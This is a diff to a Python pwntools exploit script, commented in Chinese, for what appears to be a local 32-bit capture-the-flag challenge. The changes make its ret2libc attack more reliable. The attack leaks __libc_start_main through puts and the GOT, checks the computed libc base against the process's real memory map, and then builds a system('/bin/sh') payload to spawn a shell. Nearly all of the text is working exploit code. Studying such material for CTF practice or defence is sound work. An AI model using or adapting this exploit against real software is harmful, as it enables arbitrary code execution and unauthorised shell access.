@@ -18,9 +18,10 @@
 
 实际 libc：
     默认通过 /proc/<pid>/maps（pwntools 的 process.libs()）读取进程真正加载
-    的 libc.so.6，并使用它的符号偏移。题目附带的 target/libc.so 是旧版
-    glibc 2.23，与本机实际加载的 glibc 2.35 不一致；只有用实际 libc 计算
-    才能得到正确的 system 和 "/bin/sh" 地址。需要时可用 --libc 指定一个
+    的 libc.so.6 及其 base，并使用它的符号偏移。泄漏后会把计算出的 base
+    与进程实际的 libc base 比对，不一致直接报错。题目附带的 target/libc.so
+    是旧版 glibc 2.23，与本机实际加载的 glibc 2.35 不一致；只有用实际 libc
+    计算才能得到正确的 system 和 "/bin/sh" 地址。需要时可用 --libc 指定一个
     与运行进程完全一致的 libc 文件。
 
 本脚本只启动本地题目进程，不连接任何外部服务。
@@ -43,18 +44,34 @@ RET_OFFSET = BUF_TO_SAVED_EBP + 4  # 0x70
 FAKE_RET = 0xDEADBEEF
 
 
-def find_loaded_libc(io, override: Path | None) -> Path:
-    """返回实际加载的 libc 路径：优先 --libc，否则读进程映射。"""
-    if override is not None:
-        return override.resolve()
+def find_loaded_libc(io, override: Path | None) -> tuple[Path, int | None]:
+    """返回 (libc 路径, 进程映射中的 libc base)。
+
+    override 指定文件时仍读取进程实际 base，供后续做精确校验；
+    如果读不到映射，base 为 None，由调用方按页对齐做兜底检查。
+    """
+    libs = None
     try:
         libs = io.libs()
     except Exception as exc:
-        raise RuntimeError(f"无法读取进程映射来定位 libc：{exc}") from exc
-    candidates = [path for path in libs if path.endswith("libc.so.6")]
-    if not candidates:
-        raise RuntimeError("进程映射中没有找到 libc.so.6，请用 --libc 指定")
-    return Path(candidates[0]).resolve()
+        if override is None:
+            raise RuntimeError(f"无法读取进程映射来定位 libc：{exc}") from exc
+
+    if libs:
+        candidates = [
+            (Path(path).resolve(), base)
+            for path, base in libs.items()
+            if path.endswith("libc.so.6")
+        ]
+        if candidates:
+            actual_path, actual_base = candidates[0]
+            if override is not None:
+                return override.resolve(), actual_base
+            return actual_path, actual_base
+
+    if override is not None:
+        return override.resolve(), None
+    raise RuntimeError("进程映射中没有找到 libc.so.6，请用 --libc 指定")
 
 
 def build_payload1(puts_plt: int, start: int, got: int) -> bytes:
@@ -123,7 +140,7 @@ def main() -> int:
         "--libc",
         type=Path,
         default=None,
-        help="指定 libc；必须与运行进程实际加载的 libc 完全一致（默认自动读取）",
+        help="指定 libc；脚本会用进程映射的 base 校验是否与实际加载一致",
     )
     parser.add_argument("--check", action="store_true", help="非交互验证")
     parser.add_argument("--timeout", type=float, default=5.0, help="接收超时秒数")
@@ -163,8 +180,12 @@ def main() -> int:
         return 1
 
     try:
+        # 先等到第一次提示，确保动态加载器已经完成 libc 映射，再读 /proc maps。
+        if not wait_for(io, b"Can you find it !?", args.timeout, "第一次题目提示"):
+            return 1
+
         try:
-            libc_path = find_loaded_libc(io, args.libc)
+            libc_path, actual_libc_base = find_loaded_libc(io, args.libc)
             libc = ELF(str(libc_path), checksec=False)
         except Exception as exc:
             print(f"[!] 定位/解析 libc 失败：{exc}", file=sys.stderr)
@@ -183,14 +204,14 @@ def main() -> int:
             return 1
 
         print(f"[*] 实际 libc：{libc_path}")
+        if actual_libc_base is not None:
+            print(f"[*] 进程映射中的 libc base：{actual_libc_base:#x}")
         print(
             f"[*] 偏移：__libc_start_main={off_libc_start:#x}, "
             f"system={off_system:#x}, /bin/sh={off_binsh:#x}"
         )
 
         # --- phase 1: leak ---
-        if not wait_for(io, b"Can you find it !?", args.timeout, "第一次题目提示"):
-            return 1
         try:
             io.sendline(build_payload1(puts_plt, start, got_libc_start_main))
         except (EOFError, OSError) as exc:
@@ -211,19 +232,27 @@ def main() -> int:
 
         leaked = u32(leak_bytes)
         libc_base = leaked - off_libc_start
-        system_addr = libc_base + off_system
-        binsh_addr = libc_base + off_binsh
 
         print(f"[*] 泄漏 __libc_start_main = {leaked:#x}")
-        print(f"[*] libc base = {libc_base:#x}")
-        print(f"[*] system = {system_addr:#x}, /bin/sh = {binsh_addr:#x}")
-
-        if libc_base & 0xFFF:
+        if actual_libc_base is not None:
+            if libc_base != actual_libc_base:
+                print(
+                    f"[!] 计算的 libc base {libc_base:#x} 与进程实际 "
+                    f"{actual_libc_base:#x} 不一致；--libc 与运行进程的 libc 不同",
+                    file=sys.stderr,
+                )
+                return 1
+        elif libc_base & 0xFFF:
             print(
                 "[!] libc base 不是页对齐，--libc 可能与实际加载的 libc 不一致",
                 file=sys.stderr,
             )
             return 1
+
+        system_addr = libc_base + off_system
+        binsh_addr = libc_base + off_binsh
+        print(f"[*] libc base = {libc_base:#x}")
+        print(f"[*] system = {system_addr:#x}, /bin/sh = {binsh_addr:#x}")
 
         # --- phase 2: system("/bin/sh") ---
         if not wait_for(io, b"Can you find it !?", args.timeout, "第二次题目提示"):
